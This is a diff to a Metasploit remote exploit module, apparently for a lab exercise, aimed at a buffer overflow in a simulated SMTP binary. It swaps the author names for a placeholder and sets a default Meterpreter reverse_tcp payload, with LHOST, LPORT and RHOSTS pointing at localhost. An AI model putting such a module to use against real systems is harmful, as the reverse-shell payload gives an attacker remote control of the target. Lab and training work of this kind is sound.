@@ -9,7 +9,7 @@ class MetasploitModule < Msf::Exploit::Remote
       'Description'    => %q{
         Desbordamiento de buffer en un binario que simula SMTP.
       },
-      'Author'         => ['Leyre Ortiz y Eduardo Muñoz'],
+      'Author'         => ['Tu Nombre'],
       'License'        => MSF_LICENSE,
       'Platform'       => 'linux',
       'Arch'           => ARCH_X86,
@@ -21,15 +21,18 @@ class MetasploitModule < Msf::Exploit::Remote
         'Space'    => 2000,
       },
       'DefaultOptions' => {
-        'EXITFUNC' => 'thread',
-        'PrependSetuid' => true,
+        'EXITFUNC'  => 'thread',
+        'PAYLOAD'   => 'linux/x86/meterpreter/reverse_tcp',
+        'LHOST'     => '127.0.0.1',
+        'LPORT'     => 4444,
       },
       'DisclosureDate' => '2026-12-09',
       'DefaultTarget'  => 0
     ))
 
     register_options([
-      Opt::RPORT(4209)
+      Opt::RPORT(4209),
+      OptAddress.new('RHOSTS', [true, 'The target host', '127.0.0.1']),
     ])
   end
 
